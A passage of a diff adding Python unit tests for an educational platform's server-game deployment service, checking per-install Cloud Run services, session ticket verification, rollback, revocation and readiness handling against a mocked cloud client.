+        other = {"id": "other-teacher", "role": "teacher"}
+        other_install = self.service.install_server_game(other, first["id"])
+        other_doc = self.db.collection(MODULES_COLLECTION).document(other_install["install_id"]).get().to_dict()
+        self.assertNotEqual(installed["service_name"], other_doc["service_name"])
+        second = self.publish("2.1.0")
+        self.service.build_submission(self.teacher_reviewer, second["id"])
+        self.service.approve_submission(self.teacher_reviewer, second["id"])
+        self.service.deploy_submission(self.teacher_reviewer, second["id"])
+        self.service.install_server_game(self.teacher_author, second["id"])
+        latest = self.db.collection(MODULES_COLLECTION).document(self.install_id).get().to_dict()
+        self.assertNotEqual(installed["service_name"], latest["service_name"])
+        claims = self.service.verify_game_session_ticket(ticket, expected_game_id="quiz-battle-srv", expected_class_id=self.class_id)
+        self.assertEqual(claims["version"], "2.0.0")
+        exchanged = self.service.exchange_gateway_ticket({"ticket": ticket})
+        runtime = self.service.authorize_gateway({"session_id": exchanged["session_id"], "session": exchanged["session"]})
+        self.assertEqual(runtime["origin"], installed["cloud_run_url"])
+        self.service.rollback_server_game(self.teacher_author, self.install_id, {"target_version": "2.0.0"})
+        restored = self.db.collection(MODULES_COLLECTION).document(self.install_id).get().to_dict()
+        self.assertEqual(restored["cloud_run_url"], installed["cloud_run_url"])
+        creates = [row for row in self.cloud_client.requests if row["host"] == "run.googleapis.com" and "serviceId=" in row["path"]]
+        self.assertEqual(len(creates), 3)
+        for row in creates:
+            self.assertNotIn("apiVersion", row["payload"])
+            self.assertNotIn("spec", row["payload"])
+            self.assertEqual(row["payload"]["ingress"], "INGRESS_TRAFFIC_ALL")
+            self.assertIs(row["payload"]["invokerIamDisabled"], False)
+            self.assertEqual(row["payload"]["template"]["vpcAccess"]["networkInterfaces"][0]["tags"], ["thinkgrow-untrusted-game"])
+        self.assertTrue(any(row["version"] == "v2" for row in self.cloud_client.waits))
+        self.service.revoke_submission(self.teacher_reviewer, first["id"], {"reason": "합성 철회 시험"})
+        with self.assertRaises(IdentityError) as error:
+            self.service.authorize_gateway({"session_id": exchanged["session_id"], "session": exchanged["session"]})
+        self.assertEqual(error.exception.code, "GAME_REVOKED")
+
+    def test_pending_runtime_never_marked_deployed(self):
+        submitted = self.publish()
+        self.service.build_submission(self.teacher_reviewer, submitted["id"])
+        self.service.approve_submission(self.teacher_reviewer, submitted["id"])
+        original = self.cloud_client.request
+        def not_ready(host, path, method="GET", payload=None):
+            result = original(host, path, method, payload)
+            if host == "run.googleapis.com" and method == "GET" and ":" not in path:
+                result["reconciling"] = True
+            return result
+        self.cloud_client.request = not_ready
+        with self.assertRaises(IdentityError) as error:
+            self.service.deploy_submission(self.teacher_reviewer, submitted["id"])
+        self.assertEqual(error.exception.code, "RUNTIME_NOT_READY")
+        self.assertEqual(self.service._load_submission(submitted["id"])[1]["status"], "approved")
+
+
+if __name__ == "__main__":
+    unittest.main()
